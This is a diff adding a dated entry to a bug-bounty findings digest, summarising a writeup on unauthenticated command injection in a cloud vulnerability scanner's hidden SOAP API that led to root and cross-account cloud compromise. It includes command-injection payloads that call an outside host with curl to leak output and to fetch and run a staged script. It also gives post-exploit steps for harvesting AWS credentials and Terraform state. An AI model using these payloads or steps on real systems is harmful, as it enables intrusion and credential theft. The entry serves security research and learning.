@@ -100,3 +100,15 @@ _Auto-maintained from `harness/findings.jsonl`. 5 finding(s). Full verbatim post
 - **How it was found:** Undisclosed.
 - **Takeaways / harness:** Feed/preview endpoints (`GetFeed`, `?url=`) → SSRF with `file://` and cloud metadata; replay employee-directory APIs unauthenticated. Bounty-only evidence.
 
+
+## Daily update 2026-12-14
+
+### $10,000 — unauthenticated OS command injection → root → cross-account cloud takeover in a cloud vuln-scanner (BreachQuill Labs writeup)
+
+- Posts: https://x.com/Assass1nmarcos/status/2132270041064497220 (quoting @ThisIsDK999's announcement) — verbatim: [`posts/Assass1nmarcos/2026-12-14-2132270041064497220.md`](../posts/Assass1nmarcos/2026-12-14-2132270041064497220.md)
+- Full writeup (incl. JS-rendered request/response chain): [`writeups/Assass1nmarcos/breachquill-ai-assisted-guid-to-root-2026-12-14.md`](../writeups/Assass1nmarcos/breachquill-ai-assisted-guid-to-root-2026-12-14.md)
+- **Bug class:** Unauthenticated OS command injection (CWE-78), CVSS 10.0; chained to local root and cross-account cloud compromise.
+- **Root cause:** A cloud vulnerability-scanner product exposed a hidden SOAP API (`/services/ScanService.asmx`) with no auth; the `Guid` field of `SubmitScan` was never validated and was concatenated into a shell command on the backend worker.
+- **How it was found (AI offensive tool, 1 domain, <4h to root):** empty 15-byte IIS gateway pages + 404 everywhere treated as "app reached another way"; the vendor's no-login installer was downloaded and the .NET client decompiled to recover the generated SOAP proxy (namespace + 200+ operations); triaged to credential-free operations; a read-only `GetScanJobStatus` leaked the worker launch record showing the Guid unescaped on the command line; an HTTP 500 "String or binary data would be truncated" was read as a SQL column-length oracle fixing a 45-char payload budget; whitespace tokenisation forced `${IFS}`.
+- **PoC payloads (Guid field):** `$(curl${IFS}IP:8080/rb9)` blind OOB; `$(curl${IFS}IP:8080/$(id))`; `$(curl${IFS}IP:8080/a3s3|sh)` staged script. sudo was NOPASSWD:ALL → root; then `~/.aws/credentials`, 10 Terraform `*.tfstate`, plaintext DB credential for a second cloud account.
+- **Takeaways / harness:** decompile shipped clients for undocumented endpoints; find the sink (status/echo methods) before judging exploitability; SQL-truncation 500s are length oracles; carry no-space `${IFS}` command-injection payloads; post-RCE grep AWS creds and Terraform state (secrets materialised into state are plaintext on disk).
